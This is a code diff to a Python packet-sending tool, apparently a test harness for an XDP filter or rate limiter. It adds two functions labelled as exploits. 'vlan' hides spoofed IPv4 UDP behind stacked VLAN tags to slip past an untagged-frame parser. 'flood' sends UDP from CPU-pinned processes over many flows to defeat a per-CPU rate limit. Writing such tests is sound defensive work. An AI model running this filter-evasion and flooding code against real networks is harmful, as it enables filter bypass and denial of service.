@@ -8,9 +8,16 @@
   frame6  <if> <dstmac> <src> <dst> <dport> <n_ext> <count>
                                       IPv6 TCP SYN behind n_ext destination-options headers,
                                       sent as raw Ethernet frames; prints count
+  vlan    <if> <dstmac> <src> <dst> <dport> <n_tags> <count>
+                                      IPv4 UDP behind n_tags VLAN tags (802.1ad outer,
+                                      802.1Q inner), as raw Ethernet frames; prints count
+  flood   <src> <dst> <port> <count> <procs>
+                                      UDP from one source, sent by procs processes pinned to
+                                      different CPUs, over many flows; prints count
 """
 
 import errno
+import os
 import random
 import selectors
 import socket
@@ -124,6 +131,69 @@ def frame6(ifname, dstmac, src, dst, dport, n_ext, count):
     return str(count)
 
 
+def checksum(data):
+    if len(data) % 2:
+        data += b"\0"
+    total = sum(struct.unpack(f"!{len(data) // 2}H", data))
+    total = (total >> 16) + (total & 0xFFFF)
+    total += total >> 16
+    return ~total & 0xFFFF
+
+
+def vlan(ifname, dstmac, src, dst, dport, n_tags, count):
+    """Exploit 6: an IPv4 UDP datagram behind n_tags VLAN tags. A parser that reads only
+    untagged frames never sees the source address inside."""
+    srcmac = open(f"/sys/class/net/{ifname}/address").read().strip()
+    mac = lambda m: bytes.fromhex(m.replace(":", ""))
+
+    payload = b"vlan"
+    udp = struct.pack("!HHHH", 40000, dport, 8 + len(payload), 0) + payload
+    ip = struct.pack("!BBHHHBBH4s4s", 0x45, 0, 20 + len(udp), 0, 0, 64, socket.IPPROTO_UDP, 0,
+                     socket.inet_aton(src), socket.inet_aton(dst))
+    ip = ip[:10] + struct.pack("!H", checksum(ip)) + ip[12:]
+
+    tags = b""
+    for i in range(n_tags):  # outermost first: service tags (802.1ad), then the 802.1Q tag
+        tpid = 0x8100 if i == n_tags - 1 else 0x88A8
+        tags += struct.pack("!HH", tpid, 10 + i)
+    frame = mac(dstmac) + mac(srcmac) + tags + struct.pack("!H", 0x0800) + ip + udp
+
+    s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
+    s.bind((ifname, 0))
+    for _ in range(count):
+        s.send(frame)
+    s.close()
+    return str(count)
+
+
+def flood(src, dst, port, count, procs):
+    """Exploit 7: one source, many flows, several CPUs. Each sender runs pinned to its own
+    CPU, so a multi-queue veth hands its packets to XDP on that CPU: a per-CPU rate limit
+    then lets each CPU through its own full burst."""
+    cpus = sorted(os.sched_getaffinity(0))
+    share = count // procs
+    children = []
+    for i in range(procs):
+        pid = os.fork()
+        if pid == 0:
+            os.sched_setaffinity(0, {cpus[i % len(cpus)]})
+            socks = []
+            for _ in range(16):  # 16 source ports per sender: flows hash to every queue
+                sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                sock.bind((src, 0))
+                socks.append(sock)
+            for n in range(share):
+                try:
+                    socks[n % len(socks)].sendto(b"flood", (dst, port))
+                except OSError:
+                    pass  # ICMP port unreachable reported on the socket: keep sending
+            os._exit(0)
+        children.append(pid)
+    for pid in children:
+        os.waitpid(pid, 0)
+    return str(share * procs)
+
+
 def main(argv):
     cmd, args = argv[1], argv[2:]
     if cmd == "serve":
@@ -138,6 +208,10 @@ def main(argv):
         print(sendto(args[0], int(args[1])))
     elif cmd == "spoof":
         print(spoof(args[0], int(args[1]), int(args[2])))
+    elif cmd == "vlan":
+        print(vlan(args[0], args[1], args[2], args[3], int(args[4]), int(args[5]), int(args[6])))
+    elif cmd == "flood":
+        print(flood(args[0], args[1], int(args[2]), int(args[3]), int(args[4])))
     elif cmd == "frame6":
         print(frame6(args[0], args[1], args[2], args[3], int(args[4]), int(args[5]), int(args[6])))
     else:
